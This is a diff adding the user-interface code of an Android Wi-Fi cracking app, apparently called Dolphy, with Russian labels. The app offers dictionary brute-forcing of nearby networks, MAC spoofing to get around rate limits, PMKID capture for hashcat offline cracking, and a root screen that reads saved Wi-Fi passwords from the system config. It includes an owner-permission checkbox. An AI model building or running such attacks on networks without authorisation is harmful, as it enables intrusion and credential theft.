+            ui.text(shown, "headlineMedium",
+                    color="success" if self._reveal else "secondary"),
+            ui.row([
+                self._button(ui, "👁 Скрыть" if self._reveal
+                             else "👁 Показать", self._toggle_reveal,
+                             style="tonal"),
+                self._button(ui, "✅ Скопировано" if flash
+                             else "📋 Копировать", self._copy_candidate,
+                             enabled=not self._busy, style="filled"),
+            ]),
+            ui.row([
+                self._button(ui, "📤 Поделиться", self._share_candidate,
+                             enabled=not self._busy),
+                self._button(ui, "🔳 QR-код", self._go, "qr",
+                             enabled=not self._busy),
+            ]),
+            ui.button("🗑 Очистить", self._bind(self._clear_candidate),
+                      enabled=not self._busy, style="text"),
+        ])
+
+    def _resume_ui(self, ui):
+        if not self._resume_enabled:
+            return None
+        summary = self._checkpoint_summary()
+        if not summary:
+            return None
+        return ui.card([
+            ui.text("💾  ЧЕКПОИНТ", "labelSmall", color="primary"),
+            ui.text(summary, "bodySmall", color="secondary"),
+            ui.text("Продолжить или сбросить?",
+                    "bodySmall", color="muted"),
+            ui.row([
+                self._button(ui, "▶️  Продолжить", self._start_audit,
+                             enabled=not self._busy, style="filled"),
+                self._button(ui, "🗑  Сбросить", self._clear_checkpoint,
+                             enabled=not self._busy),
+            ]),
+        ])
+
+    def _pmkid_ui(self, ui):
+        available = not self._busy
+        ssid = self._text(self._network.get("ssid")) or "—"
+
+        children = [ui.card([
+            ui.text("🎯  PMKID + HASHCAT", "labelSmall",
+                    color="secondary"),
+            ui.text("Офлайн-перебор по захваченному хешу",
+                    "bodySmall", color="secondary"),
+            ui.divider(),
+            ui.text("Сеть: " + ssid, "bodyMedium"),
+        ])]
+
+        if not self._root_available:
+            children.append(ui.card([
+                ui.text("⚠️  Требуется root", "titleMedium",
+                        color="warning"),
+                ui.text("PMKID и hashcat работают только с root",
+                        "bodySmall", color="muted"),
+            ]))
+        else:
+            status_children = [
+                ui.text("Статус PMKID", "labelSmall", color="secondary"),
+            ]
+            if self._pmkid_hex:
+                status_children.append(ui.text(
+                    "✅ Захвачен · " + self._pmkid_hash[:16] + "…",
+                    "bodyMedium", color="success"))
+            else:
+                status_children.append(ui.text(
+                    "❌ Не захвачен", "bodyMedium", color="warning"))
+            status_children.append(self._button(
+                ui, "📡  Захватить PMKID", self._capture_pmkid,
+                enabled=available and self._wpa_cli_available,
+                style="filled"))
+            children.append(ui.card(status_children))
+
+            hc_children = [
+                ui.text("hashcat", "labelSmall", color="secondary"),
+            ]
+            if self._hashcat_path:
+                hc_children.append(ui.text(
+                    "✅ " + self._hashcat_path, "bodySmall", color="success"))
+            else:
+                hc_children.append(ui.text(
+                    "❌ Не найден. Установите: /data/local/tmp/hashcat/",
+                    "bodySmall", color="warning"))
+            hc_children.append(ui.text(
+                "Словарь: " + (
+                    os.path.basename(self._enabled_dicts[0])
+                    if self._enabled_dicts else "нет"),
+                "bodySmall", color="secondary"))
+            hc_children.append(self._button(
+                ui, "🚀  Офлайн-перебор", self._crack_with_hashcat,
+                enabled=(available and bool(self._pmkid_hex)
+                         and bool(self._hashcat_path)
+                         and bool(self._enabled_dicts)),
+                style="filled"))
+            children.append(ui.card(hc_children))
+
+            children.append(ui.card([
+                ui.text("ℹ️  КАК ЭТО РАБОТАЕТ", "labelSmall",
+                        color="secondary"),
+                ui.text(
+                    "1. Сначала подключитесь к сети (cmd wifi connect-network)\n"
+                    "2. Нажмите «Захватить PMKID» — берём из PMKSA cache\n"
+                    "3. Нажмите «Офлайн-перебор» — hashcat проверит словарь",
+                    "bodySmall", color="muted"),
+            ]))
+
+        children.append(self._bottom_nav(ui))
+        return children
+
+    def _main_ui(self, ui):
+        available = not self._busy
+
+        children = [self._hero_ui(ui)]
+
+        candidate = self._candidate_ui(ui)
+        if candidate is not None:
+            children.append(candidate)
+
+        resume = self._resume_ui(ui)
+        if resume is not None:
+            children.append(resume)
+
+        progress = self._progress_ui(ui)
+        if progress is not None:
+            children.append(progress)
+
+        recent = self._recent_ui(ui)
+        if recent is not None:
+            children.append(recent)
+
+        missing = self._readiness()
+        start_style = "filled" if not missing else "tonal"
+
+        audit_children = [
+            ui.text("🔐  ПРОВЕРКА СЕТИ", "labelSmall", color="secondary"),
+            ui.checkbox(checked=self._consent,
+                        on_change=self._value(self._set_consent, refresh=True),
+                        title="Есть разрешение владельца сети",
+                        subtitle="Проверка меняет Wi-Fi-подключение",
+                        enabled=available),
+            ui.slider(value=self._settle,
+                      on_change=self._value(self._set_settle, refresh=True),
+                      minimum=int(self.MIN_SETTLE),
+                      maximum=int(self.MAX_SETTLE),
+                      steps=int(self.MAX_SETTLE - self.MIN_SETTLE),
+                      title="⏱  settle: {:.1f} с".format(self._settle)),
+            ui.checkbox(checked=self._use_adaptive_settle,
+                        on_change=self._value(self._toggle_adaptive,
+                                              refresh=True),
+                        title="Адаптивный settle",
+                        subtitle="Подстраивать паузу",
+                        enabled=available),
+            ui.checkbox(checked=self._use_ssid_gen,
+                        on_change=self._value(self._toggle_ssid_gen,
+                                              refresh=True),
+                        title="Генератор из SSID",
+                        subtitle="Кандидаты по имени",
+                        enabled=available),
+            ui.checkbox(checked=self._use_vendor_gen,
+                        on_change=self._value(self._toggle_vendor_gen,
+                                              refresh=True),
+                        title="Дефолты по вендору",
+                        subtitle="СНГ и мир",
+                        enabled=available),
+            ui.checkbox(checked=self._use_ru_gen,
+                        on_change=self._value(self._toggle_ru_gen,
+                                              refresh=True),
+                        title="Русские паттерны",
+                        subtitle="Имена, транслит, годы",
+                        enabled=available),
+            ui.checkbox(checked=self._use_morph,
+                        on_change=self._value(self._toggle_morph,
+                                              refresh=True),
+                        title="Морфинг (leet)",
+                        subtitle="a→4, e→3, o→0",
+                        enabled=available),
+            ui.checkbox(checked=self._resume_enabled,
+                        on_change=self._value(self._toggle_resume,
+                                              refresh=True),
+                        title="Сохранять прогресс",
+                        enabled=available),
+            ui.checkbox(checked=self._notify_on_found,
+                        on_change=self._value(self._toggle_notify,
+                                              refresh=True),
+                        title="Уведомление при находке",
+                        enabled=available),
+        ]
+
+        if self._root_available:
+            audit_children.extend([
+                ui.checkbox(checked=self._use_mac_spoof,
+                            on_change=self._value(self._toggle_mac_spoof,
+                                                  refresh=True),
+                            title="Смена MAC",
+                            subtitle="Обход rate-limit",
+                            enabled=available),
+                ui.slider(value=self._spoof_every,
+                          on_change=self._value(self._set_spoof_every,
+                                                refresh=True),
+                          minimum=5, maximum=50, steps=9,
+                          title="MAC каждые {} попыток".format(
+                              self._spoof_every)),
+            ])
+
+        audit_children.append(ui.text(
+            "Пауза: {:.2f} с. Минимум settle: {} с.".format(
+                self.INTER_ATTEMPT_DELAY, int(self.MIN_SETTLE)),
+            "bodySmall", color="secondary"))
+
+        if missing:
+            audit_children.append(ui.text(
+                "Не хватает:\n" + "\n".join(missing),
+                "bodySmall", color="warning"))
+
+        if self._shell_mode == "none":
+            audit_children.append(ui.row([
+                self._button(ui, "❓ Как включить перебор", self._toggle_help,
+                             style="filled"),
+                self._button(ui, "🔧 Диагностика", self._launch,
+                             self._diagnose, enabled=available),
+            ]))
+        else:
+            audit_children.append(ui.row([
+                self._button(ui, "▶️  Начать", self._start_audit,
+                             enabled=available, style=start_style),
+                self._button(ui, "⏹  Стоп", self._stop_work,
+                             enabled=self._busy, style="text"),
+            ]))
+            audit_children.append(ui.row([
+                self._button(ui, "🔧  Диагностика", self._launch,
+                             self._diagnose, enabled=available),
+                self._button(ui, "📡  К сетям", self._go, "networks",
+                             enabled=available),
+            ]))
+            if self._root_available:
+                audit_children.append(self._button(
+                    ui, "🎯  PMKID / hashcat", self._go, "pmkid",
+                    enabled=available, style="tonal"))
+
+        children.append(ui.card(audit_children))
+
+        manual_children = [
+            ui.text("🧪  ТЕСТ ОДНОГО ПАРОЛЯ", "labelSmall",
+                    color="secondary"),
+            ui.text_field(value=self._manual_password,
+                          on_change=self._value(self._set_manual),
+                          label="Пароль"),
+            ui.row([
+                self._button(ui, "▶️  Проверить", self._test_single_password,
+                             enabled=(available and not self._manual_busy
+                                      and self._shell_mode != "none"),
+                             style="filled"),
+            ]),
+        ]
+        if self._manual_result:
+            color = ("success" if "✅" in self._manual_result
+                     else "error" if "❌" in self._manual_result
+                     or "Ошибка" in self._manual_result
+                     else "warning")
+            manual_children.append(ui.text(
+                self._manual_result, "bodyMedium", color=color))
+        children.append(ui.card(manual_children))
+
+        if self._show_help:
+            children.append(ui.alert_dialog(
+                show=True,
+                title="Как включить перебор",
+                message=(
+                    "Без root и Shizuku доступен только просмотр: "
+                    "сканирование, RSSI, словари.\n\n"
+                    "• Shizuku: установите приложение Shizuku, "
+                    "запустите сервис (через ADB, Wi-Fi ADB, "
+                    "или сплит-скрин), дайте разрешение Dolphy.\n\n"
+                    "• Root: прошейте Magisk или KernelSU. "
+                    "С root работает fast switch через wpa_cli, "
+                    "MAC-спуфинг, PMKID и сохранённые Wi-Fi."),
+                confirm_text="Понятно",
+                on_confirm=self._bind(self._toggle_help),
+                on_dismiss=self._bind(self._toggle_help),
+                cancelable=True,
+            ))
+
+        children.append(self._bottom_nav(ui))
+        return children
+
+    def _networks_ui(self, ui):
+        available = not self._busy
+        networks = list(self._networks)
+        source = self._scan_source or (
+            "shell" if self._shell_mode in ("shizuku", "root") else "api")
+
+        children = [ui.card([
+            ui.text("📡  СЕТИ РЯДОМ", "labelSmall", color="secondary"),
+            ui.text("Источник: " + source, "bodySmall", color="secondary"),
+            ui.text("Последнее: " + (self._scan_time or "ещё не было"),
+                    "bodySmall", color="secondary"),
+            self._button(ui,
+                         "⏳ Сканирую…" if self._scanning
+                         else "🔍  Сканировать",
+                         self._begin_scan, enabled=available,
+                         style="filled"),
+        ])]
+
+        children.append(ui.text_field(
+            value=self._network_filter,
+            on_change=self._value(self._set_filter, refresh=True),
+            label="🔎  Фильтр по SSID или BSSID"))
+
+        query = self._network_filter.strip().casefold()
+        visible = [item for item in networks
+                   if not query
+                   or query in item["ssid"].casefold()
+                   or query in item["bssid"].casefold()]
+
+        if networks:
+            children.append(ui.text("Показано: {} / {}".format(
+                len(visible), len(networks)), "bodySmall", color="secondary"))
+
+        if not visible:
+            if query and networks:
+                msg = "🔍  По фильтру пусто"
+            elif self._scanning:
+                msg = "⏳  Сканирую…"
+            elif self._scan_attempted:
+                msg = "⚠️  Нет результатов"
+            else:
+                msg = "📡  Нажмите «Сканировать»"
+            children.append(ui.card([ui.text(msg, "bodyMedium",
+                                             color="secondary")]))
+
+        selected_bssid = self._network.get("bssid")
+        for network in visible:
+            selected = (bool(selected_bssid)
+                        and network["bssid"] == selected_bssid)
+            hidden = not network["ssid"]
+            name = network["ssid"] or "🔒 Скрытая"
+            sec = network["security"]
+            sec_icon = self.SECURITY_EMOJI.get(sec, "❔")
+            sec_name = self.SECURITY_NAMES.get(sec, "—")
+            sec_color = ("success" if sec in ("psk", "sae")
+                         else "warning" if sec in ("eap", "wep")
+                         else "secondary")
+            vendor = self._vendor_for_bssid(network.get("bssid", ""))
+
+            head = sec_icon + "  " + ("✓ " if selected else "") + name
+            card_children = [
+                ui.text(head, "titleMedium",
+                        color="primary" if selected else None),
+                ui.text("{}  ·  {}  ·  {} dBm".format(
+                    sec_name, self._band(network["frequency"]),
+                    network["rssi"]),
+                    "bodySmall", color=sec_color),
+            ]
+            if vendor:
+                card_children.append(ui.text(
+                    "🏭  " + vendor, "labelSmall", color="muted"))
+            card_children.append(ui.text(self._signal(network["rssi"]),
+                                         "bodySmall", color="secondary"))
+            card_children.append(ui.text(network["bssid"], "labelSmall",
+                                         color="muted"))
+
+            if hidden:
+                card_children.append(ui.text(
+                    "⚠️  SSID нет — выбрать нельзя",
+                    "bodySmall", color="warning"))
+
+            card_children.append(self._button(
+                ui,
+                "✓  Выбрана" if selected else "✅  Выбрать",
+                self._select_network, dict(network),
+                enabled=available and not hidden,
+                style="filled" if selected else "tonal"))
+
+            children.append(ui.card(card_children))
+
+        children.append(ui.button(
+            "🔼  Скрыть ответ" if self._show_raw else "📄  Ответ",
+            self._bind(self._toggle_raw), style="text"))
+
+        if self._show_raw:
+            children.append(ui.card([
+                ui.text("Не разобрано: {}".format(
+                    self._scan_unparsed), "bodySmall", color="secondary"),
+                ui.text((self._scan_raw or "(пусто)")[:3000],
+                        "labelSmall", color="secondary"),
+            ]))
+
+        children.append(self._bottom_nav(ui))
+        return children
+
+    def _dicts_ui(self, ui):
+        available = not self._busy
+
+        children = [ui.card([
+            ui.text("📚  СЛОВАРИ", "labelSmall", color="secondary"),
+            ui.text("UTF-8 · до 10 МБ · до 16 · до {:,} паролей".format(
+                self.MAX_PASSWORDS).replace(",", " "),
+                "bodySmall", color="secondary"),
+            ui.row([
+                self._button(ui, "📂  Файл", self._open_browser,
+                             enabled=available, style="filled"),
+                self._button(ui, "🔍  Найти .txt", self._go, "search",
+                             enabled=available),
+            ]),
+            self._button(ui, "📋  Импорт из буфера",
+                         self._import_from_clipboard,
+                         enabled=available, style="tonal"),
+        ])]
+
+        if not self._dicts:
+            children.append(ui.card([
+                ui.text("📭  Словарей нет", "titleMedium"),
+                ui.text("Открой Download или найди .txt",
+                        "bodySmall", color="secondary"),
+            ]))
+
+        for path, item in list(self._dicts.items()):
+            count = item.get("count")
+            valid = item.get("valid")
+            enabled = path in self._enabled_dicts
+            mark = "✅" if enabled else "⭕"
+            detail = ("Будет перечитан" if valid is None
+                      else "Строк: {} · валидных: {}".format(count, valid))
+
+            children.append(ui.card([
+                ui.text(mark + "  " + item["name"], "titleMedium"),
+                ui.text(detail, "bodySmall", color="secondary"),
+                ui.text(path, "labelSmall", color="muted"),
+                ui.row([
+                    self._button(ui,
+                                 "🚫  Отключить" if enabled else "✅  Включить",
+                                 lambda p=path, e=enabled:
+                                 self._enable_dictionary(p, not e),
+                                 enabled=available,
+                                 style="tonal" if enabled else "filled"),
+                    self._button(ui, "🗑  Убрать", self._delete_dictionary,
+                                 path, enabled=available, style="text"),
+                ]),
+            ]))
+
+        children.append(self._bottom_nav(ui))
+        return children
+
+    def _browser_ui(self, ui):
+        available = not self._busy
+        parent = ("/sdcard" if self._folder == "/sdcard"
+                  else os.path.dirname(self._folder))
+
+        children = [
+            ui.button("←  К словарям", self._bind(self._go, "dicts"),
+                      style="filled"),
+            ui.card([
+                ui.text("📂  ФАЙЛЫ", "labelSmall", color="secondary"),
+                ui.text(self._folder, "bodyMedium", color="primary"),
+                ui.row([
+                    self._button(ui, "⬆  Выше", self._open_browser, parent,
+                                 enabled=available),
+                    self._button(ui, "🔍  Поиск", self._go, "search",
+                                 enabled=available),
+                ]),
+                ui.row([
+                    self._button(ui, "📥 Download", self._open_browser,
+                                 "/sdcard/Download", enabled=available,
+                                 style="text"),
+                    self._button(ui, "📄 Documents", self._open_browser,
+                                 "/sdcard/Documents", enabled=available,
+                                 style="text"),
+                ]),
+            ]),
+        ]
+
+        visible = 0
+        for entry in list(self._files):
+            path = entry["path"]
+            is_folder = entry["folder"]
+            if not is_folder and not entry["name"].lower().endswith(".txt"):
+                continue
+            visible += 1
+
+            if is_folder:
+                cb = self._bind(self._open_browser, path)
+                label = "📂  Открыть"
+                emoji = "📁"
+            else:
+                cb = self._bind(self._launch,
+                                lambda p=path: self._import_dictionary(p))
+                label = "➕  Добавить"
+                emoji = "📄"
+
+            children.append(ui.card([
+                ui.text(emoji + "  " + entry["name"], "titleMedium"),
+                ui.button(label, cb, enabled=available, style="tonal"),
+            ]))
+
+        if visible == 0:
+            children.append(ui.card([
+                ui.text("📭  В папке нет .txt",
+                        "bodyMedium", color="secondary"),
+            ]))
+
+        children.append(self._bottom_nav(ui))
+        return children
+
+    def _search_ui(self, ui):
+        available = not self._busy
+        children = [
+            ui.button("←  К словарям", self._bind(self._go, "dicts"),
+                      style="filled"),
+            ui.card([
+                ui.text("🔍  ПОИСК .TXT", "labelSmall", color="secondary"),
+                ui.text_field(value=self._query,
+                              on_change=self._value(self._set_query, refresh=True),
+                              label="Часть имени файла"),
+                ui.slider(value=self._depth,
+                          on_change=self._value(self._set_depth, refresh=True),
+                          minimum=2, maximum=6, steps=3,
+                          title="Глубина: {}".format(self._depth)),
+                ui.row([
+                    self._button(ui, "🔍  Искать", self._launch,
+                                 lambda: self._search_files(False),
+                                 enabled=available, style="filled"),
+                    self._button(ui, "📄  Все .txt", self._launch,
+                                 lambda: self._search_files(True),
+                                 enabled=available),
+                ]),
+            ]),
+        ]
+
+        if self._results:
+            children.append(ui.text("Найдено: {}".format(len(self._results)),
+                                    "titleMedium", color="success"))
+            for path in list(self._results):
+                children.append(ui.card([
+                    ui.text("📄  " + os.path.basename(path), "titleMedium"),
+                    ui.text(path, "labelSmall", color="muted"),
+                    self._button(ui, "➕  Добавить", self._launch,
+                                 lambda p=path: self._import_dictionary(p),
+                                 enabled=available, style="filled"),
+                ]))
+        else:
+            children.append(ui.card([
+                ui.text("Ничего не найдено", "bodyMedium",
+                        color="secondary"),
+            ]))
+
+        children.append(self._bottom_nav(ui))
+        return children
+
+    def _saved_ui(self, ui):
+        available = not self._busy
+        children = [
+            ui.button("←  На главную", self._bind(self._go, "main"),
+                      style="filled"),
+            ui.card([
+                ui.text("🔓  СОХРАНЁННЫЕ WI-FI", "labelSmall",
+                        color="secondary"),
+                ui.text("Чтение WifiConfigStore.xml (root)",
+                        "bodySmall", color="secondary"),
+                self._button(ui, "🔄  Обновить",
+                             self._refresh_saved_wifi,
+                             enabled=available, style="filled"),
+            ]),
+        ]
+
+        with self._saved_wifi_lock:
+            items = list(self._saved_wifi)
+
+        if not self._root_available:
+            children.append(ui.card([
+                ui.text("⚠️  Требуется root", "titleMedium",
+                        color="warning"),
+            ]))
+        elif not items:
+            children.append(ui.card([
+                ui.text("📭  Ничего не прочитано", "bodyMedium",
+                        color="secondary"),
+                ui.text("Нажмите «Обновить»", "bodySmall", color="muted"),
+            ]))
+        else:
+            children.append(ui.text("Найдено: {}".format(len(items)),
+                                    "titleMedium", color="success"))
+            for item in items[:50]:
+                ssid = item.get("ssid", "")
+                psk = item.get("psk", "")
+                show = ssid in self._show_saved_psk
+                shown = psk if show else "••••••••"
+                
+                children.append(ui.card([
+                    ui.text("🔓  " + ssid, "titleMedium"),
+                    ui.text("PSK: " + shown, "bodySmall",
+                            color="success" if show else "secondary"),
+                    ui.text("BSSID: " + (item.get("bssid") or "—"),
+                            "labelSmall", color="muted"),
+                    ui.row([
+                        self._button(ui, "👁 Скрыть" if show else "👁 Показать",
+                                     lambda s=ssid: self._toggle_saved_psk(s),
+                                     style="tonal"),
+                        self._button(ui, "📋  Скопировать",
+                                     self._bind(self._copy_saved_psk, psk),
+                                     enabled=available, style="tonal"),
+                    ]),
+                    ui.button("🎯  Выбрать эту сеть",
+                              self._bind(self._use_saved_as_target, item),
+                              enabled=available, style="filled"),
+                ]))
+
+        children.append(self._bottom_nav(ui))
+        return children
+
+    def _copy_saved_psk(self, psk):
+        try:
+            android = self.api.getAndroid()
+            if android.clipboardSet(psk):
+                self._toast("PSK скопирован")
+            else:
+                self._toast("Не удалось")
+        except Exception as exc:
+            self._log("error", "copy saved: " + str(exc)[:150])
+
+    def _use_saved_as_target(self, item):
+        try:
+            ssid = item.get("ssid", "")
+            bssid = item.get("bssid", "")
+            if not ssid:
+                self._toast("Нет SSID")
+                return
+            self._network = {
+                "ssid": ssid, "bssid": bssid or "",
+                "frequency": 2437, "rssi": -50,
+                "age": "0", "flags": "", "security": "psk",
+            }
+            self._target_sec = "wpa2"
+            self._found_password = item.get("psk", "")
+            self._reveal = False
+            self._page = "main"
+            self._outcome = "Сеть: " + ssid
+            self._save()
+            self._toast("Цель: " + ssid)
+        except Exception as exc:
+            self._log("error", "use saved: " + str(exc)[:150])
+
+    def _graph_ui(self, ui):
+        try:
+            with self._rssi_lock:
+                samples = list(self._rssi_samples)
+        except Exception:
+            samples = []
+
+        ssid = self._text(self._network.get("ssid")) or "Сеть не выбрана"
+
+        if not samples:
+            html = (
+                '<!doctype html><html><head><meta charset="utf-8">'
+                '<meta name="viewport" content="width=device-width,'
+                'initial-scale=1,user-scalable=no">'
+                '<style>'
+                'html,body{width:100%;background:#14101c;color:#a89bc4;'
+                'font-family:sans-serif;margin:0;padding:40px 20px;'
+                'text-align:center}'
+                '</style></head><body>'
+                '<div style="font-size:40px">📈</div>'
+                '<div style="margin-top:20px;font-size:15px">'
+                'Нет данных RSSI</div>'
+                '<div style="margin-top:8px;font-size:12px;color:#7a6d99">'
+                'Выберите сеть — сбор каждые 2 с</div>'
+                '</body></html>'
+            )
+        else:
+            try:
+                first_ts = samples[0][0]
+                points = [((t - first_ts), r) for t, r in samples]
+                points_json = json.dumps(points)
+            except Exception:
+                points_json = "[]"
+
+            try:
+                rssi_values = [r for _, r in samples]
+                rssi_min = min(rssi_values)
+                rssi_max = max(rssi_values)
+                rssi_avg = sum(rssi_values) / len(rssi_values)
+            except Exception:
+                rssi_min, rssi_max, rssi_avg = -100, -30, -70
+
+            html = (
+                '<!doctype html><html><head><meta charset="utf-8">'
+                '<meta name="viewport" content="width=device-width,'
+                'initial-scale=1,user-scalable=no">'
+                '<style>'
+                'html,body{width:100%;height:100%;background:#14101c;'
+                'color:#e8dcff;font-family:sans-serif;margin:0;'
+                'overflow:hidden}'
+                'canvas{display:block;width:100%;height:100%}'
+                '.legend{position:absolute;top:12px;left:12px;'
+                'background:rgba(30,26,42,0.85);border-radius:12px;'
+                'padding:10px 14px;font-size:12px;line-height:1.6}'
+                '.legend .row{color:#a89bc4}'
+                '.legend b{color:#e8dcff}'
+                '</style></head><body>'
+                '<canvas id="c"></canvas>'
+                '<div class="legend">'
+                '<div class="row">min <b>' + str(rssi_min) + ' dBm</b></div>'
+                '<div class="row">max <b>' + str(rssi_max) + ' dBm</b></div>'
+                '<div class="row">avg <b>' + str(round(rssi_avg, 1))
+                + ' dBm</b></div>'
+                '<div class="row">n = <b>' + str(len(samples)) + '</b></div>'
+                '</div>'
+                '<script>'
+                'var P = ' + points_json + ';'
+                'var c = document.getElementById("c");'
+                'var ctx = c.getContext("2d");'
+                'var W, H;'
+                'function resize(){'
+                '  var dpr = window.devicePixelRatio || 1;'
+                '  W = window.innerWidth; H = window.innerHeight;'
+                '  if (W < 10 || H < 10) { W = 360; H = 420; }'
+                '  c.width = W * dpr; c.height = H * dpr;'
+                '  c.style.width = W + "px"; c.style.height = H + "px";'
+                '  ctx.setTransform(dpr, 0, 0, dpr, 0, 0);'
+                '}'
+                'function draw(){'
+                '  ctx.clearRect(0, 0, W, H);'
+                '  var padL = 40, padR = 20, padT = 30, padB = 40;'
+                '  var plotW = W - padL - padR;'
+                '  var plotH = H - padT - padB;'
+                '  if (P.length === 0) { return; }'
+                '  var maxT = 1;'
+                '  for (var i = 0; i < P.length; i++) '
+                '    if (P[i][0] > maxT) maxT = P[i][0];'
+                '  var rmin = -100, rmax = -20;'
+                '  ctx.strokeStyle = "rgba(212,180,255,0.15)";'
+                '  ctx.lineWidth = 1;'
+                '  for (var g = 0; g <= 4; g++) {'
+                '    var y = padT + plotH * g / 4;'
+                '    ctx.beginPath();'
+                '    ctx.moveTo(padL, y);'
+                '    ctx.lineTo(W - padR, y);'
+                '    ctx.stroke();'
+                '    var lvl = rmax - (rmax - rmin) * g / 4;'
+                '    ctx.fillStyle = "#a89bc4";'
+                '    ctx.font = "11px monospace";'
+                '    ctx.fillText(Math.round(lvl) + "", 6, y + 4);'
+                '  }'
+                '  ctx.beginPath();'
+                '  ctx.lineWidth = 2;'
+                '  ctx.strokeStyle = "#b088ff";'
+                '  for (var i = 0; i < P.length; i++) {'
+                '    var x = padL + plotW * (maxT > 0 ? P[i][0] / maxT : 0);'
+                '    var r = P[i][1];'
+                '    if (r < rmin) r = rmin;'
+                '    if (r > rmax) r = rmax;'
+                '    var y = padT + plotH * (rmax - r) / (rmax - rmin);'
+                '    if (i === 0) ctx.moveTo(x, y); else ctx.lineTo(x, y);'
+                '  }'
+                '  ctx.stroke();'
+                '  ctx.fillStyle = "rgba(176,136,255,0.15)";'
+                '  ctx.beginPath();'
+                '  ctx.moveTo(padL, padT + plotH);'
+                '  for (var i = 0; i < P.length; i++) {'
+                '    var x = padL + plotW * (maxT > 0 ? P[i][0] / maxT : 0);'
+                '    var r = P[i][1];'
+                '    if (r < rmin) r = rmin;'
+                '    if (r > rmax) r = rmax;'
+                '    var y = padT + plotH * (rmax - r) / (rmax - rmin);'
+                '    ctx.lineTo(x, y);'
+                '  }'
+                '  ctx.lineTo(W - padR, padT + plotH);'
+                '  ctx.closePath();'
+                '  ctx.fill();'
+                '  ctx.fillStyle = "#8f82a8";'
+                '  ctx.font = "11px monospace";'
+                '  ctx.fillText("время (с)", W - padR - 60, H - 10);'
+                '}'
+                'window.addEventListener("resize", function(){'
+                '  resize();'
+                '  draw();'
+                '});'
+                'resize();'
+                'draw();'
+                '</script></body></html>'
+            )
+
+        children = [
+            ui.card([
+                ui.text("📈  RSSI", "labelSmall", color="secondary"),
+                ui.text(ssid, "titleMedium"),
+                ui.text("Обновление 2 с · до {} точек".format(
+                    self.MAX_RSSI_SAMPLES), "bodySmall", color="secondary"),
+                ui.row([
+                    self._button(ui, "🗑  Очистить",
+                                 self._clear_rssi_samples,
+                                 enabled=not self._busy),
+                    self._button(ui, "↻  Обновить",
+                                 lambda: self._refresh(force=True),
+                                 style="text"),
+                ]),
+            ]),
+        ]
+
+        try:
+            children.append(ui.card([
+                ui.webview(html=html, height=520, fill_max_size=False),
+            ], padding=4))
+        except Exception as exc:
+            self._log("error", "graph webview: " + str(exc)[:200])
+            children.append(ui.card([
+                ui.text("График недоступен", "bodyMedium", color="error"),
+            ]))
+
+        children.append(self._bottom_nav(ui))
+        return children
+
+    def _clear_rssi_samples(self):
+        with self._rssi_lock:
+            self._rssi_samples = []
+        self._toast("График очищен")
+
+    def _qr_ui(self, ui):
+        if not self._found_password:
+            children = [
+                ui.button("←  На главную", self._bind(self._go, "main"),
+                          style="filled"),
+                ui.card([
+                    ui.text("🔳  QR", "labelSmall", color="secondary"),
+                    ui.text("Сначала нужен пароль", "bodyMedium",
+                            color="secondary"),
+                    self._button(ui, "🏠  К обзору", self._go, "main",
+                                 style="filled"),
+                ]),
+                self._bottom_nav(ui),
+            ]
+            return children
+
+        ssid = self._text(self._network.get("ssid", ""))
+        pw = self._found_password
+        wifi_str = "WIFI:S:{};T:WPA;P:{};;".format(ssid, pw)
+
+        def esc(s):
+            return (str(s).replace("&", "&amp;").replace("<", "&lt;")
+                    .replace(">", "&gt;").replace('"', "&quot;"))
+
+        # Локальный генератор QR на JS (без внешних API)
+        qr_js = """
+        var qrcode = function () {
+            var qrcode = function (typeNumber, errorCorrectionLevel) {
+                var PAD0 = 0xEC, PAD1 = 0x11;
+                var _typeNumber = typeNumber;
+                var _errorCorrectionLevel = QRErrorCorrectionLevel[errorCorrectionLevel];
+                var _modules = null, _moduleCount = 0, _dataCache = null, _dataList = [];
+                var _this = {};
+                var makeImpl = function (test, maskPattern) {
+                    _moduleCount = _typeNumber * 4 + 17;
+                    _modules = function (moduleCount) {
+                        var modules = new Array(moduleCount);
+                        for (var row = 0; row < moduleCount; row += 1) {
+                            modules[row] = new Array(moduleCount);
+                            for (var col = 0; col < moduleCount; col += 1) modules[row][col] = null;
+                        }
+                        return modules;
+                    }(_moduleCount);
+                    setupPositionProbePattern(0, 0);
+                    setupPositionProbePattern(_moduleCount - 7, 0);
+                    setupPositionProbePattern(0, _moduleCount - 7);
+                    setupPositionAdjustPattern();
+                    setupTimingPattern();
+                    setupTypeInfo(test, maskPattern);
+                    if (_typeNumber >= 7) setupTypeNumber(test);
+                    if (_dataCache == null) _dataCache = createData(_typeNumber, _errorCorrectionLevel, _dataList);
+                    mapData(_dataCache, maskPattern);
+                };
+                var setupPositionProbePattern = function (row, col) {
+                    for (var r = -1; r <= 7; r += 1) {
+                        if (row + r <= -1 || _moduleCount <= row + r) continue;
+                        for (var c = -1; c <= 7; c += 1) {
+                            if (col + c <= -1 || _moduleCount <= col + c) continue;
+                            if ((0 <= r && r <= 6 && (c == 0 || c == 6)) || (0 <= c && c <= 6 && (r == 0 || r == 6)) || (2 <= r && r <= 4 && 2 <= c && c <= 4)) _modules[row + r][col + c] = true;
+                            else _modules[row + r][col + c] = false;
+                        }
+                    }
+                };
+                var getBestMaskPattern = function () {
+                    var minLostPoint = 0, pattern = 0;
+                    for (var i = 0; i < 8; i += 1) {
+                        makeImpl(true, i);
+                        var lostPoint = QRUtil.getLostPoint(_this);
+                        if (i == 0 || minLostPoint > lostPoint) { minLostPoint = lostPoint; pattern = i; }
+                    }
+                    return pattern;
+                };
+                var setupTimingPattern = function () {
+                    for (var r = 8; r < _moduleCount - 8; r += 1) if (_modules[r][6] != null) continue; else _modules[r][6] = (r % 2 == 0);
+                    for (var c = 8; c < _moduleCount - 8; c += 1) if (_modules[6][c] != null) continue; else _modules[6][c] = (c % 2 == 0);
+                };
+                var setupPositionAdjustPattern = function () {
+                    var pos = QRUtil.getPatternPosition(_typeNumber);
+                    for (var i = 0; i < pos.length; i += 1) {
+                        for (var j = 0; j < pos.length; j += 1) {
+                            var row = pos[i], col = pos[j];
+                            if (_modules[row][col] != null) continue;
+                            for (var r = -2; r <= 2; r += 1) {
+                                for (var c = -2; c <= 2; c += 1) {
+                                    if (r == -2 || r == 2 || c == -2 || c == 2 || (r == 0 && c == 0)) _modules[row + r][col + c] = true;
+                                    else _modules[row + r][col + c] = false;
+                                }
+                            }
+                        }
+                    }
+                };
+                var setupTypeNumber = function (test) {
+                    var bits = QRUtil.getBCHTypeNumber(_typeNumber);
+                    for (var i = 0; i < 18; i += 1) {
+                        var mod = (!test && ((bits >> i) & 1) == 1);
+                        _modules[Math.floor(i / 3)][i % 3 + _moduleCount - 8 - 3] = mod;
+                    }
